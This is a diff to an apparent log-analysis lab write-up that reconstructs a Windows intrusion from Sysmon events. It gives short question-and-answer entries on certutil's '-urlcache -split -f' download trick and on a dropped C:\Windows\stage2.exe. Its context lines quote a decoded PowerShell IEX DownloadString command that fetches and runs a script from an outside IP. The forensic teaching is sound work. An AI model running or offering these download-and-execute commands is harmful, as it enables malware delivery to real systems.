@@ -70,3 +70,23 @@ Your job is to walk backward through the logs, stage by stage, and reconstruct e
 - Above, we can see the fully decoded command is `iEX (New-Object Net.WebClient).DownloadString('http://179.197.236.7/update.ps1')`. The first part, `iEX` short for `Invoke-Expression`, which tells PowerShell to execute the downloaded script directly in memory. This allows the script to run without needing to be saved as a file on the system
 
 - Answer: `IEX`
+
+### What certutil flag combination is being abused here to download a file instead of caching a certificate?
+
+- Looking at Sysmon Event ID `1`, we can see the `certutil` command which uses the `-urlcache` flag to access a URL, `-split` to handle the downloaded data in separate parts, and `-f` to force the download and overwrite an existing file if needed. These options allow Certutil to be misused as a tool for downloading files from remote servers instead of its normal certificate management purpose
+
+<p align="center">
+<img width="90%" height="90%" alt="image" src="https://github.com/user-attachments/assets/9038a9db-ce92-4cac-a746-173dc5be93e7" />
+</p>
+
+- Answer: `-urlcache -split -f`
+
+### Where is the file written to disk as a result of the command?
+
+- Looking at Sysmon Event ID `11`, we can see where the file gets written to the disk next to the field `Image:`
+
+<p align="center">
+<img width="90%" height="90%" alt="image" src="https://github.com/user-attachments/assets/99d58668-8c6c-44ba-8640-a274e1ca8de5" />
+</p>
+
+- Answer: `C:\Windows\stage2.exe`
